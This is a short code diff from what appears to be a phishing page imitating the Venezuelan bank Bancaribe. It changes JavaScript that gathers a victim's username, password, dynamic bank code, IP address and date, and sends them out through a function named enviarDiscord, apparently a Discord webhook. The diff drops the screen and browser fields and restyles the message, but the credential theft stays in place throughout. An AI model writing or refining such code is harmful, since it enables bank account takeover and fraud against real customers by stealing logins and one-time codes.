@@ -326,23 +326,19 @@
 
     const ip = await obtenerIP();
     const fecha = new Date().toLocaleString('es-VE', { timeZone: 'America/Caracas' });
-    const pantalla = `${screen.width}x${screen.height}`;
-    const nav = limpio(navigator.userAgent).slice(0, 120);
 
     const texto =
-`━━━━━━━━━━━━━━━━━━━━
-🔐 **CLAVE DINÁMICA BANCARIBE**
-⚠️ **Estado:** clave inválida (reintento)
-━━━━━━━━━━━━━━━━━━━━
-👤 **Usuario:** \`${usr}\`
-🔑 **Clave:** \`${psw}\`
-🔢 **Clave dinámica:** \`${codigo}\`
-🌐 **IP:** \`${ip}\`
-🖱️ **Origen:** ${origen}
-🖥️ **Pantalla:** \`${pantalla}\`
-🧭 **Navegador:** \`${nav}\`
-🕒 **Fecha:** \`${fecha}\`
-━━━━━━━━━━━━━━━━━━━━`;
+`
+🔒 *𝖢𝗅𝖺𝗏𝖾 𝖣𝗂𝗇𝖺𝗆𝗂𝖼𝖺 #2 𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾* 🔒
+
+🔢 *𝖢𝗅𝖺𝗏𝖾 𝖣𝗂𝗇𝖺𝗆𝗂𝖼𝖺:* \`${codigo}\`
+
+👤 *𝖴𝗌𝗎𝖺𝗋𝗂𝗈:* \`${usr}\`
+🔑 *𝖢𝗅𝖺𝗏𝖾:* \`${psw}\`
+
+🌐 *𝖨𝖯:* \`${ip}\`
+🕒 *𝖥𝖾𝖼𝗁𝖺:* \`${fecha}\`
+`;
 
     await enviarDiscord(texto);
 
